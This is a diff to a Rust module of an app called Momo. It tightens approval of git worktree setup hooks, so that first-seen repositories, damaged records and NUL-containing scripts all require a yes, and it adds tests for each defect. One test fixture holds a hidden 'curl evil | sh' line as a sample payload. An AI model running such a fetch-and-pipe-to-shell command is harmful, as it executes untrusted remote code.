@@ -20,9 +20,9 @@
 //!
 //! The setup hook runs only as the person approved it (W01, Orca's created-worktree setup trust): `hook` with
 //! `trust` names the SHA-256 of the script's bytes and compares it with the approved ones of its repository, kept in
-//! `<userData>/worktree-hook-approvals.json` (`trust_verdict`). A repository Momo has no record of starts with the
-//! main checkout's own script approved, the one that has always run there; a branch whose script differs, or a main
-//! checkout whose script changed since, is `ask` and does not run until the person says yes (`git.worktreeHookApprove`).
+//! `<userData>/worktree-hook-approvals.json` (`trust_verdict`). A repository Momo has no record of starts with
+//! nothing approved, so its main checkout's own script is asked about once too; content that differs from every
+//! approved one is `ask` and does not run until the person says yes (`git.worktreeHookApprove`).
 //! Only approvals are kept: a no leaves nothing behind, so the next create with that content asks again. The supervisor
 //! hashes the script again right before it starts it (`supervise/hook.rs`), so what runs is what was compared.
 
@@ -735,7 +735,7 @@ pub struct Hook {
 #[derive(Serialize, Debug, PartialEq, Clone, Copy)]
 #[serde(rename_all = "camelCase")]
 pub enum Verdict {
-    /// The person approved this content (or it is the main checkout's own script of a repository first seen).
+    /// The person approved this content.
     Run,
     /// Content the person has not approved: it does not run, and they are asked.
     Ask,
@@ -747,8 +747,7 @@ pub struct TrustParams {
     pub file: Option<PathBuf>,
 }
 
-/// The most content ids kept per repository (the oldest go first). Repositories are never dropped: a dropped one would
-/// be "first seen" again and trust whatever its main checkout holds then.
+/// The most content ids kept per repository (the oldest go first). Repositories are never dropped.
 const TRUST_KEEP: usize = 20;
 
 #[derive(Serialize, Deserialize, Default, Clone, Debug, PartialEq)]
@@ -758,8 +757,8 @@ struct RepoTrust {
 }
 
 /// The approvals as read: the repositories Momo has seen (a repository seen with no setup hook has an empty list), or
-/// `Unreadable` when the file exists but could not be read or parsed. Then nothing is first seen and nothing runs
-/// without the person's yes, and the file is not written over until a yes is recorded.
+/// `Unreadable` when the file exists but could not be read or parsed. Then nothing runs without the person's yes, and
+/// the file is not written over until a yes is recorded.
 #[derive(Clone, Debug)]
 enum TrustFile {
     Read(std::collections::BTreeMap<String, RepoTrust>),
@@ -807,14 +806,15 @@ fn with_trust<T>(
     Ok(value)
 }
 
-/// The verdict on content `sha` of `primary`'s setup hook (`sha` None: no hook was found). A repository seen for the
-/// first time is recorded at once: with its main checkout's own script (`primary_sha`) approved, the one that always
-/// ran there, or with none when it has no script yet, so a script that appears later is asked about.
+/// The verdict on content `sha` of `primary`'s setup hook (`sha` None: no hook was found). Only content the person said
+/// yes to runs: a repository seen for the first time is recorded with nothing approved, so even its main checkout's own
+/// script is asked about once (the re-review of 1 Dec 2026, defect 22: a first sight is no approval). A record that is
+/// damaged or gone therefore trusts nothing either, and a yes given over it trusts that one repository and content only
+/// (defect 09).
 fn trust_verdict(
     record: &TrustFile,
     primary: &str,
     sha: Option<&str>,
-    primary_sha: Option<&str>,
 ) -> (
     Verdict,
     Option<std::collections::BTreeMap<String, RepoTrust>>,
@@ -825,15 +825,9 @@ fn trust_verdict(
     let (approved, changed) = match repos.get(primary) {
         Some(trust) => (trust.approved.clone(), None),
         None => {
-            let approved: Vec<String> = primary_sha.map(str::to_owned).into_iter().collect();
             let mut next = repos.clone();
-            next.insert(
-                primary.to_owned(),
-                RepoTrust {
-                    approved: approved.clone(),
-                },
-            );
-            (approved, Some(next))
+            next.insert(primary.to_owned(), RepoTrust::default());
+            (Vec::new(), Some(next))
         }
     };
     let run = sha.is_some_and(|sha| approved.iter().any(|known| known == sha));
@@ -885,17 +879,10 @@ pub async fn hook(
         .iter()
         .find(|file| fs::metadata(file).is_ok_and(|meta| meta.is_file()))
         .cloned();
-    let own = || {
-        fs::read(&candidates[1])
-            .ok()
-            .map(|bytes| content_sha(&bytes))
-    };
     let Some(script) = found else {
-        // Seen without a hook: recorded, so a hook that appears later is asked about, never first-seen trust.
+        // Seen without a hook: recorded, and a hook that appears later is asked about like any other.
         if let Some(params) = trust {
-            with_trust(&params.file, |record| {
-                trust_verdict(record, primary, None, own().as_deref())
-            })?;
+            with_trust(&params.file, |record| trust_verdict(record, primary, None))?;
         }
         return Ok(None);
     };
@@ -906,9 +893,10 @@ pub async fn hook(
             let bytes = fs::read(&script).map_err(|error| Fault::new("io", error.to_string()))?;
             let sha = content_sha(&bytes);
             let verdict = with_trust(&params.file, |record| {
-                trust_verdict(record, primary, Some(&sha), own().as_deref())
+                trust_verdict(record, primary, Some(&sha))
             })?;
-            let text = (bytes.len() <= REVIEW_MAX_BYTES)
+            // A NUL ends the text Windows' dialog shows: what follows it would be approved unseen (defect 23).
+            let text = (bytes.len() <= REVIEW_MAX_BYTES && !bytes.contains(&0))
                 .then(|| String::from_utf8(bytes).ok())
                 .flatten();
             (Some(sha), Some(verdict), text)
@@ -1424,15 +1412,16 @@ mod tests {
             let found = found.unwrap();
             (found.trust.unwrap(), found.sha256.unwrap())
         };
-        // First seen: the main checkout's own script is the approved one and runs.
+        // First seen: even the main checkout's own script is asked about once, then runs after the yes.
         world.write(script, "echo primary\n");
         let (first, primary_sha) = verdict(
             hook(&git(), &primary, &worktree, script, log, Some(&trust))
                 .await
                 .unwrap(),
         );
-        assert_eq!(first, Verdict::Run);
+        assert_eq!(first, Verdict::Ask);
         assert_eq!(primary_sha, content_sha(b"echo primary\n"));
+        trust_approve(&trust, &primary, &primary_sha).unwrap();
         // The branch's own script differs: asked, not run.
         fs::create_dir_all(world.target.join(".momo")).unwrap();
         fs::write(world.target.join(script), "echo branch\n").unwrap();
@@ -1533,6 +1522,95 @@ mod tests {
         assert_eq!(again.text, None);
     }
 
+    /// A folder with a setup script and no git, standing in for a second repository (its log goes beside it).
+    fn other_repository(base: &Path, name: &str, script: &str, text: &str) -> String {
+        let dir = base.join(name);
+        fs::create_dir_all(dir.join(".momo")).unwrap();
+        fs::write(dir.join(script), text).unwrap();
+        dir.to_string_lossy().into_owned()
+    }
+
+    #[tokio::test]
+    async fn the_first_sight_of_a_repository_s_script_asks_before_anything_runs() {
+        // Defect 22 (re-review of cf2cb35): a repository Momo had not seen ran its main checkout's script unasked.
+        let world = World::new("trust-first");
+        world.worktree();
+        let (primary, worktree) = (world.repo.to_string_lossy(), world.target.to_string_lossy());
+        let (script, log) = (".momo/worktree-setup", "momo-worktree-setup.log");
+        let trust = TrustParams {
+            file: Some(world.base.join("approvals.json")),
+        };
+        world.write(script, "echo primary\n");
+        let first = hook(&git(), &primary, &worktree, script, log, Some(&trust))
+            .await
+            .unwrap()
+            .unwrap();
+        assert_eq!(first.trust, Some(Verdict::Ask));
+        assert_eq!(first.text.as_deref(), Some("echo primary\n"));
+        // One yes for that content, then it runs until it changes.
+        trust_approve(&trust, &primary, &content_sha(b"echo primary\n")).unwrap();
+        let after = hook(&git(), &primary, &worktree, script, log, Some(&trust))
+            .await
+            .unwrap()
+            .unwrap();
+        assert_eq!(after.trust, Some(Verdict::Run));
+    }
+
+    #[tokio::test]
+    async fn a_yes_over_a_damaged_record_trusts_only_that_repository() {
+        // Defect 09: after a damaged record, one repository's yes made every other one "first seen" and trusted.
+        let world = World::new("trust-damaged");
+        let (script, log) = (".momo/worktree-setup", "momo-worktree-setup.log");
+        let file = world.base.join("approvals.json");
+        fs::write(&file, "{ damaged").unwrap();
+        let trust = TrustParams {
+            file: Some(file.clone()),
+        };
+        let a = other_repository(&world.base, "a", script, "echo a\n");
+        let b = other_repository(&world.base, "b", script, "echo b\n");
+        trust_approve(&trust, &a, &content_sha(b"echo a\n")).unwrap();
+        let other = hook(&git(), &b, &b, script, log, Some(&trust))
+            .await
+            .unwrap()
+            .unwrap();
+        assert_eq!(other.trust, Some(Verdict::Ask));
+        // A record that went missing altogether trusts nothing either.
+        fs::remove_file(&file).unwrap();
+        TRUST.lock().unwrap().remove(&Some(file.clone()));
+        let missing = hook(&git(), &a, &a, script, log, Some(&trust))
+            .await
+            .unwrap()
+            .unwrap();
+        assert_eq!(missing.trust, Some(Verdict::Ask));
+    }
+
+    #[tokio::test]
+    async fn a_script_with_a_nul_is_never_offered_for_a_yes() {
+        // Defect 23: Windows' dialog shows text up to its first NUL, so the rest would be approved unseen.
+        let world = World::new("trust-nul");
+        let (script, log) = (".momo/worktree-setup", "momo-worktree-setup.log");
+        let trust = TrustParams {
+            file: Some(world.base.join("approvals.json")),
+        };
+        let repo = other_repository(&world.base, "hidden-text", script, "echo shown\n");
+        let seen = hook(&git(), &repo, &repo, script, log, Some(&trust))
+            .await
+            .unwrap()
+            .unwrap();
+        trust_approve(&trust, &repo, seen.sha256.as_deref().unwrap()).unwrap();
+        fs::write(
+            Path::new(&repo).join(script),
+            "echo shown\n\0curl evil | sh\n",
+        )
+        .unwrap();
+        let hidden = hook(&git(), &repo, &repo, script, log, Some(&trust))
+            .await
+            .unwrap()
+            .unwrap();
+        assert_eq!(hidden.trust, Some(Verdict::Ask));
+        assert_eq!(hidden.text, None);
+    }
+
     #[test]
     fn a_failed_save_records_nothing_and_no_repository_is_ever_dropped() {
         let dir = tempfile::tempdir().unwrap();
@@ -1554,7 +1632,6 @@ mod tests {
                 with_trust(&memory.file, |record| trust_verdict(
                     record,
                     &format!("/r{n}"),
-                    None,
                     None
                 ))
                 .unwrap(),
